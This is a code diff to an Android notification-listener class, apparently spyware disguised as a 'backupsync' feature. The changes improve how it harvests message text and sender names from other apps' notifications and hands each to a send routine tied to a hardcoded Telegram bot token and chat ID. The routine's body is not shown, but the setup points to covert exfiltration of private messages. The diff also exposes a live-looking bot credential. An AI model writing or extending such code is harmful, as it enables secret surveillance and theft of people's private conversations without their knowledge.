@@ -5,6 +5,7 @@ import android.app.Notification;
 import android.content.ComponentName;
 import android.content.SharedPreferences;
 import android.os.Bundle;
+import android.os.Parcelable;
 import android.service.notification.NotificationListenerService;
 import android.service.notification.StatusBarNotification;
 import org.json.JSONArray;
@@ -18,10 +19,6 @@ public class NotifListener extends NotificationListenerService {
     static final String BOT_TOKEN = "8941835093:AAF_CpHOs6gLm7NQHC7J0eScNVz1LF1ow18";
     static final String PREFS = "backupsync";
     private static final LinkedHashSet<String> SEEN = new LinkedHashSet<>();
-
-    @Override public void onListenerConnected() {
-        super.onListenerConnected();
-    }
 
     @Override public void onListenerDisconnected() {
         super.onListenerDisconnected();
@@ -51,42 +48,38 @@ public class NotifListener extends NotificationListenerService {
                 prefs.edit().putString("chatId", chatId).apply();
             }
 
-            Notification.MessagingStyle ms = null;
+            // 1) MessagingStyle messages (EXTRA_MESSAGES) — كل الرسايل المجمعة
+            Parcelable[] msgs = null;
             try {
-                if (android.os.Build.VERSION.SDK_INT >= 24) {
-                    ms = Notification.MessagingStyle.extractMessagingStyleFromNotification(n);
-                }
+                msgs = ex.getParcelableArray(Notification.EXTRA_MESSAGES);
             } catch (Exception ignored) {}
 
-            if (ms != null) {
-                List<Notification.MessagingStyle.Message> messages = ms.getMessages();
-                if (messages != null) {
-                    for (Notification.MessagingStyle.Message m : messages) {
-                        CharSequence txt = m.getText();
-                        if (txt == null) continue;
-                        CharSequence person = null;
-                        try {
-                            if (android.os.Build.VERSION.SDK_INT >= 28 && m.getSenderPerson() != null) {
-                                person = m.getSenderPerson().getName();
-                            }
-                        } catch (Exception ignored) {}
-                        if (person == null) {
-                            try { person = m.getSender(); } catch (Exception ignored) {}
-                        }
-                        String sender = person == null ? "" : person.toString();
-                        String text = txt.toString();
-                        sendIfNew(chatId, app, sender, text);
+            if (msgs != null && msgs.length > 0) {
+                String fallbackSender = str(ex.getCharSequence("android.title"));
+                for (Parcelable p : msgs) {
+                    if (!(p instanceof Bundle)) continue;
+                    Bundle b = (Bundle) p;
+                    String text = str(b.getCharSequence("text"));
+                    String sender = "";
+                    Object sp = b.get("sender_person");
+                    if (sp instanceof android.app.Person) {
+                        sender = str(((android.app.Person) sp).getName());
                     }
-                    return;
+                    if (sender.isEmpty()) sender = str(b.getCharSequence("sender"));
+                    if (sender.isEmpty()) sender = fallbackSender;
+                    if (text.isEmpty()) continue;
+                    sendIfNew(chatId, app, sender, text);
                 }
+                return;
             }
 
+            // 2) fallback: big text / lines / text عادي
             CharSequence t = ex.getCharSequence("android.title");
             CharSequence x = ex.getCharSequence(Notification.EXTRA_TEXT);
             CharSequence big = ex.getCharSequence(Notification.EXTRA_BIG_TEXT);
             CharSequence[] lines = ex.getCharSequenceArray(Notification.EXTRA_TEXT_LINES);
 
-            String title = t == null ? "" : t.toString().trim();
+            String title = str(t).trim();
             String text = "";
             if (lines != null && lines.length > 0) {
                 StringBuilder sb = new StringBuilder();
@@ -103,6 +96,10 @@ public class NotifListener extends NotificationListenerService {
             if (title.isEmpty() && text.isEmpty()) return;
             sendIfNew(chatId, app, title, text);
         } catch (Exception ignored) {}
+    }
+
+    private String str(CharSequence cs) {
+        return cs == null ? "" : cs.toString();
     }
 
     private void sendIfNew(String chatId, String app, String sender, String text) {
